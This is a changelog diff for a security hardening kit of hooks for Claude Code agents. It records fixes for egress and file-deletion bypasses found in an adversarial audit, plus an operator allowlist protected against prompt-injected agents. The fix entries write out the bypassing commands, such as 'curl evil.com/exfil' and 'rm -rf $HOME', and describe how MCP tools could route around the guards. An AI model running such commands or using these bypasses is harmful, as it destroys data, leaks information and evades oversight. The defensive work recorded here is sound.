@@ -4,6 +4,75 @@ All notable changes to this project will be documented in this file.
 Format follows [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
 Versioning follows [SemVer](https://semver.org/).
 
+## [0.4.0] — 2026-07-03
+
+Two confirmed egress/destruction bypasses closed, plus an operator command
+trust mechanism. An adversarial audit piped crafted tool calls through the
+live hooks and found ordinary command forms — not exotic evasion — slipping
+the regex tiers in the default profile.
+
+### Fixed
+
+- **network-egress: schemeless and uppercase-scheme URLs are no longer
+  ignored.** `curl evil.com/exfil` (curl defaults to `http://`) and
+  `curl HTTPS://evil.com` both previously extracted no domain and passed
+  through as if they were `curl --help` — a trivial exfiltration hole, and
+  one the sandbox does not backstop because curl is intentionally kept
+  networked. The URL scheme match is now case-insensitive, curl/wget bare
+  hostnames are extracted (with a file-extension filter so `--cacert ca.pem`
+  is not misread as a host), and a curl/wget whose target is an unresolvable
+  variable/substitution is blocked as unverifiable.
+- **deny-destructive: variable, subshell, and reversed-flag delete targets
+  are now caught.** `rm -rf $HOME`, `rm -rf "$HOME"`, `rm -rf "$(pwd)"`,
+  `rm --force --recursive /tmp/x` (long flags in either order) and `rm -Rf /`
+  (capital-R recursive) all previously slipped the tier-1 regex. Since the
+  default `standard` sandbox mounts the filesystem read-write, those actually
+  executed. Recursive-force `rm` at a `/`~ literal, a `.`/`..` target, a
+  wildcard, or a variable/substitution target is now blocked (the variable
+  form is a warn-stop pointing at `!` / the command-allowlist; the target is
+  anchored to the immediate argument so `rm -rf ./build && echo $DONE` is
+  not a false positive).
+
+### Added
+
+- **Operator command-allowlist** (`~/.claude/command-allowlist.json`) — the
+  persistent "it's blocked but I say run it" escape hatch you asked for.
+  `deny-destructive.js` and `network-egress.js` consult it and pass a command
+  that exactly matches an `allowedCommands` entry (whitespace-normalized) or
+  any `allowedPatterns` regex, overriding even a hard block. For a one-off,
+  `! <command>` in Claude Code is still the zero-config path.
+- **`scripts/allow-command.js`** — CLI to manage the command-allowlist:
+  add exact commands or `--pattern` regexes, `--list`, `--dry-run`, `--yes`,
+  timestamped backup before every write. `npm run allow-command`.
+- **command-allowlist is write-protected on every surface.** The new file is
+  added to `file-access.js`, `sandbox-exec.js`, and `mcp-guard.js` protected
+  lists, so a (possibly prompt-injected) agent cannot allowlist its own
+  command. The trust anchor is the operator editing a protected file outside
+  the session — identical to how `!` works.
+- **mcp-guard now protects the kit's own config files.** Previously
+  `mcp-guard.js` blocked only `/etc/*` absolute paths — an MCP filesystem
+  tool could rewrite `network-allowlist.json`, the policy files, or the audit
+  log, routing around the meta-attack closure that already covered the
+  Bash/file surfaces. All hardening config files are now blocked on the MCP
+  surface too.
+
+### Changed
+
+- **sandbox-exec stands down under Claude Code's native sandbox.** When a
+  project sets `CLAUDE_NATIVE_SANDBOX=1`, the hook passes the command through
+  unwrapped instead of nesting bwrap inside the native sandbox's bwrap (which
+  fails at the kernel). All other hooks stay active for defense in depth. The
+  WSL2 tmpfs target resolution was also refactored so a symlinked credential
+  dir can never reach the mount step and abort the whole sandbox.
+
+### Tests
+
+Test count: **201** (up from 184). 17 new tests cover the schemeless/
+uppercase/dynamic egress cases, the `rm` indirection cases (with a
+false-positive guard), the operator override (exact + pattern, and that a
+non-listed command still blocks), and command-allowlist tamper protection
+across the file, Bash, and MCP surfaces.
+
 ## [0.3.1] — 2026-05-14
 
 Operator ergonomics — additive only, no policy changes.
